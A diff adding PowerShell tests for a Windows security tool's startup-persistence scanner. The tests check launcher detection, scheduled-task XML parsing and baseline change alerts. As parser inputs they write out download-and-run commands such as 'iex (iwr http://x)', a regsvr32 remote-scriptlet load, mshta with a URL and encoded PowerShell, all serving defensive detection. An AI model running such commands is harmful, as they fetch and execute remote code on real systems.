@@ -4764,6 +4764,202 @@ public class RootsProbe
     Check 'USB expulsar: las pruebas se ejecutan sin errores' $false $_.Exception.Message
 }
 
+# --- Arranque: entradas ------------------------------------------------------------------
+Section 'Arranque: entradas'
+function New-StartupEntry([string]$loc, [string]$scope, [string]$name, [string]$cmd) {
+    $e = New-Object ClamGuard.StartupEntry
+    $e.Location = [Enum]::Parse([ClamGuard.StartupLocation], $loc)
+    $e.Scope = $scope; $e.Name = $name; $e.Command = $cmd; $e.Source = 'test'
+    return $e
+}
+function New-StartupList([object[]]$items) {
+    $l = New-Object 'System.Collections.Generic.List[ClamGuard.StartupEntry]'
+    foreach ($x in $items) { $l.Add($x) }
+    return ,$l
+}
+$suDir = Join-Path ([IO.Path]::GetTempPath()) ('ClamGuardTest-arranque-' + [Guid]::NewGuid().ToString('N'))
+try {
+    $noFile = [Func[string,bool]]{ param($p) $false }
+    $known = @('C:\Program Files\X\x.exe')
+    $someFiles = [Func[string,bool]]{ param($p) $known -contains $p }.GetNewClosure()
+
+    # Resolucion del ejecutable.
+    $r = [ClamGuard.StartupCommand]::Resolve('"C:\Program Files\X\x.exe" --min', $noFile)
+    Check 'Arranque: con comillas y argumentos se queda con el ejecutable' ($r.Executable -eq 'C:\Program Files\X\x.exe' -and -not $r.IsLauncher -and -not $r.InlineOnly) "exe=$($r.Executable)"
+    $r = [ClamGuard.StartupCommand]::Resolve('C:\Program Files\X\x.exe /a', $someFiles)
+    Check 'Arranque: sin comillas prueba prefijos que existen' ($r.Executable -eq 'C:\Program Files\X\x.exe') "exe=$($r.Executable)"
+    $r = [ClamGuard.StartupCommand]::Resolve('C:\Program Files\X\x.exe /a', $noFile)
+    Check 'Arranque: sin comillas ni archivos corta en la extension ejecutable' ($r.Executable -eq 'C:\Program Files\X\x.exe') "exe=$($r.Executable)"
+    $r = [ClamGuard.StartupCommand]::Resolve('%ProgramData%\a\b.exe -x', $noFile)
+    Check 'Arranque: expande las variables' ($r.Executable -eq (Join-Path $env:ProgramData 'a\b.exe')) "exe=$($r.Executable)"
+    $r = [ClamGuard.StartupCommand]::Resolve('\SystemRoot\System32\drivers\x.sys', $noFile)
+    Check 'Arranque: \SystemRoot\ de los servicios' ($r.Executable -eq (Join-Path $env:WINDIR 'System32\drivers\x.sys')) "exe=$($r.Executable)"
+    $r = [ClamGuard.StartupCommand]::Resolve('\??\C:\Drivers\y.sys', $noFile)
+    Check 'Arranque: quita el \??\ de los servicios' ($r.Executable -eq 'C:\Drivers\y.sys') "exe=$($r.Executable)"
+    $r = [ClamGuard.StartupCommand]::Resolve('System32\drivers\z.sys', $noFile)
+    Check 'Arranque: ruta de servicio relativa a Windows' ($r.Executable -eq (Join-Path $env:WINDIR 'System32\drivers\z.sys')) "exe=$($r.Executable)"
+    $r = [ClamGuard.StartupCommand]::Resolve('', $noFile)
+    Check 'Arranque: comando vacio sin ejecutable ni excepcion' ($r -ne $null -and $r.Executable -eq $null)
+
+    # Lanzadores.
+    $r = [ClamGuard.StartupCommand]::Resolve('rundll32.exe C:\Users\a\AppData\x.dll,Run', $noFile)
+    Check 'Arranque: rundll32 analiza la DLL' ($r.IsLauncher -and $r.Payload -eq 'C:\Users\a\AppData\x.dll' -and -not $r.InlineOnly) "payload=$($r.Payload)"
+    $r = [ClamGuard.StartupCommand]::Resolve('powershell -WindowStyle Hidden -File C:\x\a.ps1', $noFile)
+    Check 'Arranque: powershell -File analiza el script' ($r.IsLauncher -and $r.Payload -eq 'C:\x\a.ps1' -and -not $r.InlineOnly) "payload=$($r.Payload)"
+    $r = [ClamGuard.StartupCommand]::Resolve('pwsh.exe -NoProfile -File "C:\a b\c.ps1" -Arg 1', $noFile)
+    Check 'Arranque: pwsh -File con comillas' ($r.IsLauncher -and $r.Payload -eq 'C:\a b\c.ps1') "payload=$($r.Payload)"
+    $r = [ClamGuard.StartupCommand]::Resolve('powershell -enc SQBFAFgA', $noFile)
+    Check 'Arranque: powershell -enc es solo en linea' ($r.IsLauncher -and $r.InlineOnly -and $r.Payload -eq $null) "payload=$($r.Payload)"
+    $r = [ClamGuard.StartupCommand]::Resolve('powershell.exe -NoP -EncodedCommand SQBFAFgA', $noFile)
+    Check 'Arranque: powershell -EncodedCommand es solo en linea' ($r.InlineOnly)
+    $r = [ClamGuard.StartupCommand]::Resolve('powershell -Command "iex (iwr http://x)"', $noFile)
+    Check 'Arranque: powershell -Command en linea' ($r.InlineOnly)
+    $r = [ClamGuard.StartupCommand]::Resolve('mshta https://x/y.hta', $noFile)
+    Check 'Arranque: mshta con URL es solo en linea' ($r.IsLauncher -and $r.InlineOnly -and $r.Payload -eq $null)
+    $r = [ClamGuard.StartupCommand]::Resolve('mshta javascript:alert(1)', $noFile)
+    Check 'Arranque: mshta javascript: es solo en linea' ($r.InlineOnly)
+    $r = [ClamGuard.StartupCommand]::Resolve('mshta.exe C:\x\a.hta', $noFile)
+    Check 'Arranque: mshta con archivo local analiza el .hta' ($r.Payload -eq 'C:\x\a.hta' -and -not $r.InlineOnly) "payload=$($r.Payload)"
+    $r = [ClamGuard.StartupCommand]::Resolve('wscript "C:\a b\c.vbs"', $noFile)
+    Check 'Arranque: wscript analiza el .vbs' ($r.IsLauncher -and $r.Payload -eq 'C:\a b\c.vbs') "payload=$($r.Payload)"
+    $r = [ClamGuard.StartupCommand]::Resolve('cscript.exe //B //Nologo C:\x\s.js', $noFile)
+    Check 'Arranque: cscript salta sus opciones' ($r.Payload -eq 'C:\x\s.js') "payload=$($r.Payload)"
+    $r = [ClamGuard.StartupCommand]::Resolve('regsvr32 /s C:\x.dll', $noFile)
+    Check 'Arranque: regsvr32 /s analiza la DLL' ($r.IsLauncher -and $r.Payload -eq 'C:\x.dll') "payload=$($r.Payload)"
+    $r = [ClamGuard.StartupCommand]::Resolve('regsvr32 /s /n /u /i:http://x/a.sct scrobj.dll', $noFile)
+    Check 'Arranque: regsvr32 con /i:http es solo en linea' ($r.InlineOnly)
+    $bat = @('C:\x\run.bat')
+    $batExists = [Func[string,bool]]{ param($p) $bat -contains $p }.GetNewClosure()
+    $r = [ClamGuard.StartupCommand]::Resolve('cmd.exe /c C:\x\run.bat', $batExists)
+    Check 'Arranque: cmd /c con una ruta que existe' ($r.IsLauncher -and $r.Payload -eq 'C:\x\run.bat' -and -not $r.InlineOnly) "payload=$($r.Payload)"
+    $r = [ClamGuard.StartupCommand]::Resolve('cmd /c echo hola > C:\x\y.txt', $batExists)
+    Check 'Arranque: cmd /c sin ruta existente es solo en linea' ($r.InlineOnly -and $r.Payload -eq $null) "payload=$($r.Payload)"
+    $r = [ClamGuard.StartupCommand]::Resolve('cmd /c start "" powershell -enc SQBFAFgA', $noFile)
+    Check 'Arranque: cmd /c start powershell -enc es solo en linea' ($r.InlineOnly)
+    $r = [ClamGuard.StartupCommand]::Resolve('"C:\Program Files\X\x.exe" --min', $noFile)
+    Check 'Arranque: un programa normal no es un lanzador' (-not $r.IsLauncher -and $r.Payload -eq $null)
+
+    # XML de tareas programadas.
+    $taskXml = @'
+<?xml version="1.0" encoding="UTF-16"?>
+<Task version="1.2" xmlns="http://schemas.microsoft.com/windows/2004/02/mit/task">
+  <Triggers><LogonTrigger><Enabled>true</Enabled></LogonTrigger></Triggers>
+  <Actions Context="Author">
+    <Exec>
+      <Command>%windir%\system32\x.exe</Command>
+      <Arguments>/a /b</Arguments>
+    </Exec>
+    <Exec>
+      <Command>C:\Program Files\Y\y.exe</Command>
+    </Exec>
+    <ComHandler><ClassId>{00000000-0000-0000-0000-000000000000}</ClassId></ComHandler>
+  </Actions>
+</Task>
+'@
+    $cmds = [ClamGuard.SystemStartupSource]::ParseTaskXml($taskXml)
+    Check 'Arranque: XML de tarea con dos acciones Exec' ($cmds.Count -eq 2) "n=$($cmds.Count)"
+    Check 'Arranque: XML de tarea une Command y Arguments' ($cmds.Count -ge 1 -and $cmds[0] -eq '%windir%\system32\x.exe /a /b') "c=$($cmds[0])"
+    Check 'Arranque: XML de tarea entrecomilla un Command con espacios' ($cmds.Count -ge 2 -and $cmds[1] -eq '"C:\Program Files\Y\y.exe"') "c=$($cmds[1])"
+    $bad = @([ClamGuard.SystemStartupSource]::ParseTaskXml('<Task><Actions><Exec>'))
+    Check 'Arranque: XML de tarea danado devuelve una lista vacia' ($bad.Count -eq 0) "n=$($bad.Count)"
+    $dtd = @([ClamGuard.SystemStartupSource]::ParseTaskXml('<?xml version="1.0"?><!DOCTYPE t [<!ENTITY e "x">]><Task><Actions><Exec><Command>&e;</Command></Exec></Actions></Task>'))
+    Check 'Arranque: XML de tarea con DTD se rechaza' ($dtd.Count -eq 0) "n=$($dtd.Count)"
+
+    # Diferencias con la linea base.
+    New-Item -ItemType Directory -Path $suDir | Out-Null
+    $blPath = Join-Path $suDir 'startup-baseline.json'
+    $first = $false
+    $e1 = New-StartupEntry 'RunKey' 'HKLM64' 'App1' '"C:\Program Files\A\a.exe" --min'
+    $e2 = New-StartupEntry 'Service' 'System' 'Svc1' '\SystemRoot\System32\drivers\s.sys'
+    $bl = [ClamGuard.StartupBaseline]::Load($blPath)
+    $bl.FileExists = $noFile
+    $d = $bl.Diff((New-StartupList @($e1, $e2)), [ref]$first)
+    Check 'Arranque: linea base vacia no devuelve nada' ($d.Count -eq 0 -and $first) "n=$($d.Count) first=$first"
+    $bl.Save($blPath)
+    Check 'Arranque: linea base vacia se guarda' (Test-Path $blPath)
+
+    $bl = [ClamGuard.StartupBaseline]::Load($blPath)
+    $bl.FileExists = $noFile
+    $d = $bl.Diff((New-StartupList @($e1, $e2)), [ref]$first)
+    Check 'Arranque: las mismas entradas no devuelven nada' ($d.Count -eq 0 -and -not $first) "n=$($d.Count) first=$first"
+
+    $e3 = New-StartupEntry 'RunKey' 'HKLM64' 'Nuevo' 'C:\Users\a\AppData\Roaming\n.exe'
+    $d = $bl.Diff((New-StartupList @($e1, $e2, $e3)), [ref]$first)
+    Check 'Arranque: una entrada Run nueva aparece' ($d.Count -eq 1 -and $d[0].Name -eq 'Nuevo' -and -not $first) "n=$($d.Count)"
+
+    $e3b = New-StartupEntry 'RunKey' 'HKLM64' 'Nuevo' 'C:\Users\a\AppData\Roaming\otro.exe'
+    $d = $bl.Diff((New-StartupList @($e1, $e2, $e3b)), [ref]$first)
+    Check 'Arranque: el mismo nombre con otro ejecutable aparece' ($d.Count -eq 1 -and $d[0].Command -eq $e3b.Command) "n=$($d.Count)"
+
+    $e3c = New-StartupEntry 'RunKey' 'HKLM64' 'Nuevo' 'C:\Users\a\AppData\Roaming\otro.exe --tray'
+    $d = $bl.Diff((New-StartupList @($e1, $e2, $e3c)), [ref]$first)
+    Check 'Arranque: el mismo ejecutable con otros argumentos no aparece' ($d.Count -eq 0) "n=$($d.Count)"
+    $d = $bl.Diff((New-StartupList @($e1, $e2, $e3c)), [ref]$first)
+    Check 'Arranque: el mismo ejecutable no aparece' ($d.Count -eq 0) "n=$($d.Count)"
+
+    $e4 = New-StartupEntry 'RunKey' 'HKLM64' 'Ps' 'powershell -enc SQBFAFgA'
+    $d = $bl.Diff((New-StartupList @($e1, $e2, $e3c, $e4)), [ref]$first)
+    $e4b = New-StartupEntry 'RunKey' 'HKLM64' 'Ps' 'powershell -enc QQBCAEMA'
+    $d = $bl.Diff((New-StartupList @($e1, $e2, $e3c, $e4b)), [ref]$first)
+    Check 'Arranque: otro comando en linea con el mismo lanzador aparece' ($d.Count -eq 1 -and $d[0].Name -eq 'Ps') "n=$($d.Count)"
+
+    $d = $bl.Diff((New-StartupList @($e1, $e2, $e4b)), [ref]$first)
+    $d = $bl.Diff((New-StartupList @($e1, $e2, $e3c, $e4b)), [ref]$first)
+    Check 'Arranque: una entrada quitada y vuelta a poner aparece' ($d.Count -eq 1 -and $d[0].Name -eq 'Nuevo') "n=$($d.Count)"
+
+    $e5 = New-StartupEntry 'RunKey' 'HKLM32' 'Wow' 'C:\x\wow.exe'
+    $d = $bl.Diff((New-StartupList @($e1, $e2, $e3c, $e4b, $e5)), [ref]$first)
+    Check 'Arranque: la primera entrada de HKLM32 aparece (no es un scope nuevo)' ($d.Count -eq 1 -and -not $first) "n=$($d.Count) first=$first"
+
+    $sid = 'S-1-5-21-1111111111-2222222222-3333333333-1001'
+    $base = @($e1, $e2, $e3c, $e4b, $e5)
+    $sidEntries = @()
+    for ($k = 1; $k -le 5; $k++) { $sidEntries += New-StartupEntry 'RunKey' $sid ('U' + $k) ('C:\Users\u\AppData\Local\p' + $k + '.exe') }
+    $d = $bl.Diff((New-StartupList ($base + $sidEntries)), [ref]$first)
+    Check 'Arranque: un SID nuevo con 5 entradas no devuelve ninguna' ($d.Count -eq 0 -and $first) "n=$($d.Count) first=$first"
+    $e6 = New-StartupEntry 'RunOnceKey' $sid 'U6' 'C:\Users\u\AppData\Local\p6.exe'
+    $d = $bl.Diff((New-StartupList ($base + $sidEntries + @($e6))), [ref]$first)
+    Check 'Arranque: una entrada nueva en un SID ya visto aparece' ($d.Count -eq 1 -and $d[0].Name -eq 'U6' -and -not $first) "n=$($d.Count) first=$first"
+    $d = $bl.Diff((New-StartupList $base), [ref]$first)
+    $d = $bl.Diff((New-StartupList ($base + $sidEntries + @($e6))), [ref]$first)
+    Check 'Arranque: un SID que se descarga y vuelve no avisa' ($d.Count -eq 0 -and -not $first) "n=$($d.Count) first=$first"
+
+    # Scopes presentes sin entradas: la primera entrada posterior avisa.
+    $sid2 = 'S-1-5-21-1111111111-2222222222-3333333333-1002'
+    $scopes = New-Object 'System.Collections.Generic.List[string]'
+    $scopes.Add($sid2)
+    $d = $bl.Diff((New-StartupList $base), $scopes, [ref]$first)
+    Check 'Arranque: un SID presente sin entradas se registra en silencio' ($d.Count -eq 0 -and $first) "n=$($d.Count) first=$first"
+    $e7 = New-StartupEntry 'RunKey' $sid2 'Mal' 'C:\Users\v\AppData\Roaming\m.exe'
+    $d = $bl.Diff((New-StartupList ($base + @($e7))), $scopes, [ref]$first)
+    Check 'Arranque: la primera entrada de un SID ya registrado aparece' ($d.Count -eq 1 -and $d[0].Name -eq 'Mal' -and -not $first) "n=$($d.Count) first=$first"
+
+    # Persistencia de lo visto.
+    $bl.Save($blPath)
+    $bl2 = [ClamGuard.StartupBaseline]::Load($blPath)
+    $bl2.FileExists = $noFile
+    $d = $bl2.Diff((New-StartupList ($base + @($e7))), $scopes, [ref]$first)
+    Check 'Arranque: la linea base guardada recuerda entradas y scopes' ($d.Count -eq 0 -and -not $first) "n=$($d.Count) first=$first"
+
+    # Archivo danado o ausente: se incorpora todo en silencio.
+    [IO.File]::WriteAllText($blPath, '{"Entries":[{"Loc')
+    $bl3 = [ClamGuard.StartupBaseline]::Load($blPath)
+    $bl3.FileExists = $noFile
+    $d = $bl3.Diff((New-StartupList ($base + @($e7))), [ref]$first)
+    Check 'Arranque: archivo de linea base danado no devuelve nada' ($d.Count -eq 0 -and $first) "n=$($d.Count) first=$first"
+    $e8 = New-StartupEntry 'StartupFolder' 'Common' 'z.lnk' 'C:\Users\Public\z.exe'
+    $d = $bl3.Diff((New-StartupList ($base + @($e7, $e8))), [ref]$first)
+    Check 'Arranque: tras rehacer la foto vuelve a avisar' ($d.Count -eq 1 -and $d[0].Name -eq 'z.lnk' -and -not $first) "n=$($d.Count)"
+    Remove-Item $blPath -Force
+    $bl4 = [ClamGuard.StartupBaseline]::Load($blPath)
+    $d = $bl4.Diff((New-StartupList @($e1, $e8)), [ref]$first)
+    Check 'Arranque: sin archivo de linea base no devuelve nada' ($d.Count -eq 0 -and $first) "n=$($d.Count) first=$first"
+} catch {
+    Check 'Arranque: las pruebas se ejecutan sin errores' $false $_.Exception.Message
+} finally {
+    Remove-Item $suDir -Recurse -Force -ErrorAction SilentlyContinue
+}
+
 Write-Host ''
 Write-Host ("Resultado: {0} correctas, {1} fallidas" -f $script:passed, $script:failures)
 if ($script:failures -gt 0) { exit 1 } else { exit 0 }
